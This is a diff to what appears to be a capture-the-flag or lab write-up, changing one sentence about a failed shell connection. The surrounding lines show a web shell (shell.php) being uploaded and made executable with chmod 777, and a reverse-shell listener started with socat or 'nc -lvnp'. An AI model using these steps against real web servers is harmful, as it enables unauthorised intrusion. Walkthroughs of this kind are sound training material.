@@ -90,7 +90,7 @@ put shell.php           // upload to web server
 site chmod 777 shell.php             // make it can execute in web server
 ```
 ![h4cked](images/web.png)
-Go to website and execute in path. Red line highlight mean it can't connect to shell we need to create listener first.
+Go to website and execute in path. (ERROR: Shell connection terminated) mean it can't connect to shell we need to create listener first.
 ```shell
 socat TCP-LISTEN:56123,bind=192.168.131.66,range=10.48.191.127/32,fork STDOUT
 //*note it can also use "nc -lvnp 56123" to create listener it have same result
